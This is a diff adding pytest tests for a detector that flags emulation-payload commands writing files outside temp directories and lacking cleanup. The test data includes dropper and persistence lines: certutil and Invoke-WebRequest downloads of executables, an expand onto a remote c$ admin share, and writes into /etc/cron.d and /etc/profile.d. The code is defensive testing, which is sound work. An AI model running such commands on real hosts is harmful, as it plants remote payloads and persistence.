@@ -199,3 +199,107 @@ async def test_healthcheck_without_destructive_inject_adds_nothing(monkeypatch: 
     rows: list[dict[str, Any]] = [{"inject_id": "i3", "inject_title": "Clean", "inject_injector_contract": "c3"}]
     content = await _healthcheck(monkeypatch, rows, {"c3": _contract("whoami")})
     assert "ERROR" not in content
+
+
+# xtm-one #4652: a file written outside temp is destructive too.
+EXPAND = (
+    'expand -f:* "C:\\Users\\Public\\Music\\go4.cab" "\\\\#{HOSTNAME}\\c$\\programdata\\microsoft\\drm"\n'
+    'dir "\\\\#{HOSTNAME}\\c$\\programdata\\microsoft\\drm"'
+)
+
+
+def test_an_expand_to_an_admin_share_is_flagged() -> None:
+    assert destructive_command_markers(EXPAND) == ["expand outside temp"]
+
+
+def test_the_same_expand_to_temp_is_not_flagged() -> None:
+    for dest in ("%TEMP%\\drm", "C:\\Windows\\Temp\\drm", "$env:TEMP\\drm", "%TMP%"):
+        command = f'expand -f:* "C:\\Users\\Public\\Music\\go4.cab" "{dest}"'
+        assert destructive_command_markers(command) == [], dest
+
+
+def test_read_only_listing_is_not_flagged() -> None:
+    assert destructive_command_markers('dir "\\\\#{HOSTNAME}\\c$\\programdata\\microsoft\\drm"') == []
+    assert destructive_command_markers("dir C:\\ProgramData") == []
+
+
+@pytest.mark.parametrize(
+    ("command", "marker"),
+    [
+        ("copy C:\\Users\\Public\\x.dll C:\\ProgramData\\x.dll", "copy outside temp"),
+        ("xcopy /y x.dll C:\\ProgramData\\", "xcopy outside temp"),
+        ("robocopy C:\\src C:\\ProgramData\\dst x.dll", "robocopy outside temp"),
+        ("move x.dll \\\\host\\c$\\Windows\\x.dll", "move outside temp"),
+        ("Copy-Item -Path x.dll -Destination C:\\ProgramData\\x.dll", "Copy-Item outside temp"),
+        ("Move-Item x.dll $env:APPDATA\\x.dll", "Move-Item outside temp"),
+        ("New-Item -ItemType File -Path C:\\ProgramData\\flag.txt", "New-Item outside temp"),
+        ("Set-Content -Path C:\\ProgramData\\flag.txt -Value 1", "Set-Content outside temp"),
+        ("'x' | Out-File C:\\Users\\Public\\flag.txt", "Out-File outside temp"),
+        ("Add-Content C:\\ProgramData\\log.txt 'x'", "Add-Content outside temp"),
+        ("'x' | Out-File -Encoding utf8 C:\\ProgramData\\x.txt", "Out-File outside temp"),
+        ("Set-Content -Value 1 C:\\ProgramData\\flag.txt", "Set-Content outside temp"),
+        ("Add-Content -Force -Encoding ascii C:\\ProgramData\\log.txt 'x'", "Add-Content outside temp"),
+        ("certutil -urlcache -f http://h/x.exe C:\\ProgramData\\x.exe", "certutil outside temp"),
+        ("Invoke-WebRequest -Uri http://h/x -OutFile C:\\ProgramData\\x.exe", "Invoke-WebRequest outside temp"),
+        ("iwr http://h/x -OutFile %PUBLIC%\\x.exe", "iwr outside temp"),
+        ("curl -o /usr/local/bin/x http://h/x", "curl outside temp"),
+        ("wget -O /opt/x http://h/x", "wget outside temp"),
+        ("cp /tmp/x /etc/cron.d/x", "cp outside temp"),
+        ("mv x /usr/bin/x", "mv outside temp"),
+        ("echo x | tee /etc/profile.d/x.sh", "tee outside temp"),
+        ("echo x > /etc/motd", "> outside temp"),
+        ('powershell -c "Copy-Item x.dll C:\\ProgramData\\x.dll"', "Copy-Item outside temp"),
+    ],
+)
+def test_file_writes_outside_temp_are_flagged(command: str, marker: str) -> None:
+    assert destructive_command_markers(command) == [marker]
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "copy x.dll %TEMP%\\x.dll",
+        "Copy-Item x.dll -Destination $env:TEMP\\x.dll",
+        "certutil -urlcache -f http://h/x.exe C:\\Windows\\Temp\\x.exe",
+        "Invoke-WebRequest http://h/x -OutFile $env:TMP\\x.exe",
+        "curl -o /tmp/x http://h/x",
+        "wget -O /var/tmp/x http://h/x",
+        "cp a /tmp/b",
+        "echo x > /tmp/out.txt",
+        "whoami > nul",
+        "ls -la 2>/dev/null",
+        "copy a.txt b.txt",
+        "curl http://h/x",
+        "certutil -hashfile C:\\Windows\\System32\\cmd.exe",
+        "Get-Content C:\\ProgramData\\x.txt",
+        "cmd /c whoami 2>&1",
+    ],
+)
+def test_temp_relative_and_read_only_commands_are_not_flagged(command: str) -> None:
+    assert destructive_command_markers(command) == [], command
+
+
+def test_a_file_write_with_a_cleanup_command_returns_nothing() -> None:
+    assert destructive_without_cleanup({"command_content": EXPAND, "payload_cleanup_command": "rmdir /s /q x"}) == []
+    assert destructive_without_cleanup({"command_content": EXPAND}) == ["expand outside temp"]
+
+
+async def test_healthcheck_names_an_enabled_file_write_inject_without_cleanup(monkeypatch: pytest.MonkeyPatch) -> None:
+    rows: list[dict[str, Any]] = [
+        {"inject_id": "i1", "inject_title": "Expand cab", "inject_injector_contract": "c1"},
+        {"inject_id": "i2", "inject_title": "Expand to temp", "inject_injector_contract": "c2"},
+    ]
+    contracts = {"c1": _contract(EXPAND), "c2": _contract("expand -f:* x.cab %TEMP%\\drm")}
+    content = await _healthcheck(monkeypatch, rows, contracts)
+    assert "ERROR destructive_without_cleanup: inject i1 (Expand cab)" in content
+    assert "expand outside temp" in content
+    assert "i2 (Expand to temp)" not in content
+
+
+async def test_a_file_write_payload_without_cleanup_is_created_disabled(monkeypatch: pytest.MonkeyPatch) -> None:
+    api = _OpenAEV(_contract(EXPAND))
+    content = await _add(monkeypatch, api)
+    post = next(c for c in api.calls if c["method"] == "post")
+    assert post["json"]["inject_enabled"] is False
+    assert api.stored["inject_enabled"] is False
+    assert "expand outside temp" in content
